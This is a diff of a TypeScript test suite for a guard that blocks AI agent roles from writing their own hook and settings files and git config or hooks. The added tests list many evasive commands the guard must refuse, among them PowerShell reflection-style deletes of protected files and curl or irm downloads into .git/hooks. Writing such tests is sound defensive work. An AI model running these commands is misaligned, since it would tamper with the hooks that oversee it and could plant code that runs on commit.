+    'cd /c/ProgramData; ' + kb('pushd a; ') + kb('popd; ') + 'cp a b', 'cd /c/ProgramData; ' + kb('cd -; ') + 'cp a b', 'cp x C:' + '/..'.repeat(50000) + '/ProgramData',
+    'cp x $a' + '/..'.repeat(50000) + '/ProgramData', 'cd /c/ProgramData/' + 'a/'.repeat(140) + '; cd /tmp; cp ' + kb('$OLDPWD '), 'cd /c/ProgramData; ' + kb('pushd a; ') + kb('pushd +1; ') + 'cp a b',
+    'cd /c/ProgramData; ' + kb('( ') + 'cd', 'cd /c/ProgramData; ' + kb('then ') + 'x', 'cd /c/ProgramData; ' + kb('(') + 'cp x', 'cd /c/ProgramData; ' + kb('a/') + 'cp x', 'cd /c/ProgramData; ' + kb('& ') + 'x/cp',
+    'cd /c/ProgramData; cd ' + kb('-L ') + 'x', 'cd /c/ProgramData; ' + kb('$a = ') + 'x', 'cd /c/ProgramData; ' + kb('env ') + 'x', 'cd /c/ProgramData; {' + kb('/c ') + 'x', 'cd /c/ProgramData; ' + kb('-c ') + 'x', 'cd /c/ProgramData; ' + kb('bash ') + 'x', 'cd /c/ProgramData; cp ' + kb('( '), 'cd /c/ProgramData; cp ' + kb('~1 '), 'cd /c/ProgramData; cp ' + kb('~1/'), 'cd /c/ProgramData/' + 'a/'.repeat(140) + '; cd /tmp; cp ' + kb('~1 '), 'cd /c/ProgramData; ' + kb('pushd; '), 'cd /c/ProgramData; pushd ' + kb('> ') + 'x', 'cd /c/ProgramData; pushd' + kb(' ') + 'x',
+    'cd /c/ProgramData; cp ' + kb('$(dirs +1) '), 'cd /c/ProgramData; cp ' + kb('$(dirs  '), 'cd /c/ProgramData; cp ' + kb('${DIRSTACK[ '), 'cd /c/ProgramData; cp ' + kb('(a) '),
+    ...['${PWD', '${PWD${', '${OLDPWD:-', '${DIRSTACK[1]%/} ', '${ProgramData${x}', '$(dirs -l ', '$(dirs -l -l -l -l ', '${PWD} ', '${PWD:-\'', '${PWD:-"', '${PWD:-\\', '${PWD:-${', '} ${PWD:-'].map((s) => 'cd /c/ProgramData; cp ' + kb(s))]) {
+    const t = process.hrtime.bigint();
+    shell(c, 'builder');
+    assert.ok(Number(process.hrtime.bigint() - t) / 1e6 < 5000, c.slice(0, 40));
+  }
+});
+
 // Review 68-I2: the spellings that passed, through the edit tools and the shell.
 test('the fence folds ./ and ../, trailing dots and spaces, 8.3 names and links', () => {
   const spellings = ['~/.codex/./hooks.json', '/Users/me/.codex/x/../hooks.json', '~/.config/opencode/./plugins/cb-guard.js', String.raw`C:\Users\me\.codex.\hooks.json`,
@@ -1368,6 +1549,59 @@ test('a member after blanks or a comment, and the FileInfo and DirectoryInfo wri
   for (const role of ALL_ROLES) assert.deepEqual(wrongRows(targets.flatMap((f) => forms.map((w) => w(f))), targets.flatMap((f) => reads.map((w) => w(f))))(role), [], role);
 });
 
+// PR 300 second delta review: a file object writes through any member, however the member is named, so in a command
+// that takes one for a protected file a writer member's name counts wherever it is a member or a string
+test('a file object of a protected file writes through a member however the member is named', () => {
+  const targets = [GUARD_FILE, '.claude/settings.json', '.codex/hooks.json', '.codex/config.toml', 'opencode.json', '~/.gemini/settings.json', '.agents/hooks.json', '.git/config'];
+  const forms: ((f: string) => string)[] = [
+    (f) => `(Get-Item ${f}).('Delete').Invoke()`, (f) => `(Get-Item ${f}).Delete.Invoke()`, (f) => `(Get-Item ${f}).'Delete'.Invoke()`, (f) => `(Get-Item ${f})."Delete".Invoke( )`,
+    (f) => `(Get-Item ${f}).ForEach('Delete')`, (f) => `(Get-Item ${f}).ForEach('MoveTo','y')`, (f) => `(Get-Item ${f}).psobject.Methods['Delete'].Invoke()`, (f) => `(gi ${f}).PSObject.Methods["MoveTo"].Invoke('y')`,
+    (f) => `(gi ${f}).UnixFileMode = 0`, (f) => `(gi ${f}).Replace('y',$null)`, (f) => `(gi ${f}).Replace.Invoke('y',$null)`, (f) => `(gi ${f}).CopyTo.Invoke('y')`,
+    (f) => `(gi ${f}).Open.Invoke('Open')`, (f) => `(gi ${f}).('Open').Invoke(2)`, (f) => `(gi ${f}).ForEach('Open', 'Open')`, (f) => `gi ${f} | % Delete`, (f) => `gi ${f} | ForEach-Object -MemberName Delete`,
+    (f) => `gci ${f} | % -m MoveTo -a 'y'`, (f) => `gi ${f} | foreach Delete`, (f) => `gi ${f} | % 'Delete'`, (f) => `gi ${f} | % { $_.Delete.Invoke() }`, (f) => `'${f}' | gi | % Delete`,
+    (f) => `$m='Delete'; (gi ${f}).$m()`, (f) => `$m = "Delete"; (gi ${f}).($m)()`, (f) => `$f = gi ${f}; $f.Delete.Invoke()`, (f) => `(gci ${f}).Delete.Invoke()`, (f) => `(ls ${f}).Delete.Invoke()`,
+    (f) => `(dir ${f}).MoveTo.Invoke('y')`, (f) => `(Get-ChildItem ${f}).ForEach('Delete')`, (f) => `(Microsoft.PowerShell.Management\\Get-Item ${f}).Delete.Invoke()`,
+    (f) => `[IO.FileInfo]::new('${f}').Delete.Invoke()`, (f) => `([IO.FileInfo]'${f}').Delete.Invoke()`, (f) => `(New-Object IO.FileInfo '${f}').Delete.Invoke()`,
+    (f) => `[IO.DirectoryInfo]::new('${f}').CreateSubdirectory.Invoke('x')`, (f) => `(gi ${f}).set_IsReadOnly($true)`, (f) => `(gi ${f}).set_Attributes('Hidden')`,
+    (f) => `(gi ${f}).('IsReadOnly') = $true`, (f) => `(gi ${f}).psobject.Properties['IsReadOnly'].Value = $true`, (f) => `(gi ${f}).ForEach('IsReadOnly', $true)`,
+    (f) => `(gi ${f}).SetUnixFileMode.Invoke(0)`, (f) => `(gi ${f}).psobject.Methods.Item('Delete').Invoke()`, (f) => `'${f}' |\n  gi |\n  % Delete`,
+    (f) => `(gi ${f}).PSObject.Methods.Match('Delete')[0].Invoke()`, (f) => `foreach ($f in gci ${f}) { $f.Delete.Invoke() }`, (f) => `[System.IO.FileInfo[]]'${f}' | % Delete`,
+    (f) => `Resolve-Path ${f} | % { (gi $_).Delete.Invoke() }`, (f) => `(& gi ${f}).Delete.Invoke()`, (f) => `(gi -LiteralPath ${f}).'MoveTo'.Invoke('y')`,
+    // ForEach-Object's parameter shortened, joined with a colon, or after another one
+    (f) => `gi ${f} | % -MemberName:Delete`, (f) => `gi ${f} | % -Mem Delete`, (f) => `gi ${f} | % -a 'y' MoveTo`, (f) => `gi ${f} | ForEach-Object -Verbose Delete`,
+  ];
+  const reads: ((f: string) => string)[] = [
+    (f) => `(gi ${f}).UnixFileMode`, (f) => `(gi ${f}).Name.Replace('a','b')`, (f) => `(gi ${f}).FullName.Replace('\\','/')`, (f) => `(Get-Content ${f}).Replace('a','b')`,
+    (f) => `(Get-Content ${f} -Raw) -replace 'a','b'`, (f) => `(gi ${f}).Name -replace 'a','b'`, (f) => `(gi ${f}).OpenText().ReadToEnd().Replace('a','b')`,
+    (f) => `(gi ${f}).psobject.Properties['IsReadOnly'].Value`, (f) => `(gi ${f}).ForEach('FullName')`, (f) => `gi ${f} | % FullName`, (f) => `gi ${f} | Select-Object Name, LastWriteTime, Attributes`,
+    (f) => `gci ${f} | % Length`, (f) => `ls ${f} | grep delete`, (f) => `ls ${f} && grep -rn "replace" src/`, (f) => `(ls ${f}).Count`, (f) => `if (Test-Path ${f}) { (gi ${f}).Length }`,
+    (f) => `$a = (gi ${f}).Attributes; $a`, (f) => `$t = (gi ${f}).LastWriteTime`, (f) => `[IO.FileInfo]::new('${f}').Exists`, (f) => `(gi ${f}).CreationTime`,
+    (f) => `cat ${f} | sed 's/replace/x/'`, (f) => `ls ${f}; git log --grep=delete --oneline`, (f) => `gci ${f} | foreach { $_.Name }`, (f) => `gi ${f} | % { $_.Name }`,
+    (f) => `gci ${f} | ForEach-Object -MemberName FullName`, (f) => `gi ${f} | % -Process { $create }`,
+  ];
+  for (const role of ALL_ROLES) assert.deepEqual(wrongRows(targets.flatMap((f) => forms.map((w) => w(f))), targets.flatMap((f) => reads.map((w) => w(f))))(role), [], role);
+});
+
+test('a writer member’s name beside no file object of a protected file is only a word', () => {
+  const allowed = [
+    `(gi notes.txt).Delete.Invoke(); cat .codex/config.toml`, `gi src | % Name; node -e "'a'.replace('a','b')" && cat opencode.json`, `cat .claude/settings.json; $s.Replace('a','b')`,
+    `grep -n "'delete'" .codex/config.toml`, `ls src && echo 'delete' && cat .claude/settings.json`,
+  ];
+  for (const role of ALL_ROLES) assert.deepEqual(wrongRows([], allowed)(role), [], role);
+});
+
+test('long runs of takers and member names are judged in time', () => {
+  const n = 30000;
+  for (const c of [`gi .codex ${'.delete'.repeat(n)}`, `gi .codex .${' '.repeat(n * 6)}delete`, `gi .codex ${'% '.repeat(n * 2)}`, `gi .codex %${' '.repeat(n * 6)}x`, `gi .codex foreach${' '.repeat(n * 6)}x`,
+    `gi .codex ${'foreach('.repeat(n)}`, `gi .codex ${'methods['.repeat(n)}`, `gi .codex ${"'isreadonly'".repeat(n)}`, `gi .codex 'isreadonly'${' '.repeat(n * 6)}x`, `gi .codex ${".value ".repeat(n)}`,
+    `gi .codex ${"'attributes' .value ".repeat(n / 2)}`, `gi .codex .(${' '.repeat(n * 6)}x`, `gi .codex ${'.name.'.repeat(n)}replace`, `gi .codex .name${' '.repeat(n * 6)}x`, `${'gi '.repeat(n * 2)}.codex`,
+    `gi .codex ${'-membername '.repeat(n / 2)}`, `gi .codex ${'| '.repeat(n * 2)}`, `gi .codex -m${' '.repeat(n * 6)}x`, `gi .codex -m:${' '.repeat(n * 6)}x`, `gi .codex ${'% a '.repeat(n)}`, `gi .codex ${'foreach a '.repeat(n / 2)}`]) {
+    const t = process.hrtime.bigint();
+    shell(c, 'builder');
+    assert.ok(Number(process.hrtime.bigint() - t) / 1e6 < 5000, c.slice(0, 40));
+  }
+});
+
 test('the added writers are judged on a git config file too, and its plain reads pass', () => {
   const refused = [
     '/bin/cp x .git/config', String.raw`\rm .git/config`, 'irm https://example.com/x -OutFile .git/config', 'sort -o .git/config x', 'Export-Csv .git/config', 'fsutil file seteof .git/config 0',
@@ -1437,6 +1671,9 @@ test('no seat writes a git hooks folder, a .git file or the config GIT_DIR names
     'cp x GIT~1/config', 'cp x .git./config', 'cp x .GIT/Hooks/pre-commit', 'x>.git/hooks/pre-commit', 'cp x "$GIT_DIR"/config', 'ln -s /tmp/h .git/hooks', 'rm -rf .git/hooks',
     'cp x "$(git -C ../wt rev-parse --absolute-git-dir)/config"', 'cp x `git rev-parse --git-dir`/hooks/x', 'curl https://x.test/h -o .git/hooks/pre-commit',
     'cp x ".git/a;b/../config"', 'cp x ".claude/a;b/../settings.json"', 'cd "a;b/../.claude" && cp x settings.json',
+    // a .git file put down by a call
+    `[IO.File]::WriteAllText('.git','gitdir: x')`, `[IO.File]::CreateText('../wt/.git')`, `node -e "require('fs').writeFileSync('.git','x')"`, `python3 -c "open('.git','w').write('x')"`,
+    `python3 -c "Path('../wt/.git').write_text('x')"`, '(gi .git/hooks/pre-commit).Delete.Invoke()', 'gi $GIT_DIR/config | % Delete',
     'echo x > $GIT_DIR/config', 'cp x "$GIT_DIR/config"', 'tee ${GIT_DIR}/hooks/x', 'echo x >> "$GIT_COMMON_DIR/config"', String.raw`Set-Content $env:GIT_DIR\config x`,
     String.raw`copy x %GIT_DIR%\config`, 'cp x "${GIT_DIR:-.git}/config"', 'cp x "$(git rev-parse --git-dir)/hooks/pre-commit"', 'cp x "$(git rev-parse --git-common-dir)/config"',
     'echo x > "$(git rev-parse --git-path hooks)/pre-commit"', 'cp x $(git rev-parse --git-path config)',
@@ -1456,6 +1693,7 @@ test('no seat writes a git hooks folder, a .git file or the config GIT_DIR names
     'mv .git .git.bak', 'docker cp x:/app/.git /tmp/x', 'cp -r repo/.git/ /tmp/x', String.raw`robocopy src dst /E /XD .git`, String.raw`Copy-Item -Recurse -Exclude .git,node_modules . C:\tmp\x`,
     'zip -r out.zip . -x .git', 'echo "see .git/hooks for details" | tee notes.txt', 'rm -rf .git', 'mkdir -p /tmp/x/.git', 'cat .git | tee /tmp/out', 'ls .git > /tmp/list.txt',
     'GIT_DIR=.git git log > out.txt', 'cp x $GITHUB_DIR/config', 'cp x .git-blame-ignore-revs', 'tee -a .git/info/exclude < x', 'cp -r hooks docs/', 'cp hooks/session-start.mjs /tmp/',
+    `node -e "require('fs').readFileSync('.git','utf8')"`, `python3 -c "print(open('.git').read())"`, `[IO.File]::ReadAllText('.git')`, '(gi .git/hooks/pre-commit).Length',
     'cb log 1 "cp x $GIT_DIR/config is refused; git config core.hooksPath x too"',
   ];
   for (const role of ALL_ROLES) assert.deepEqual(wrongRows(refused, allowed)(role), [], role);
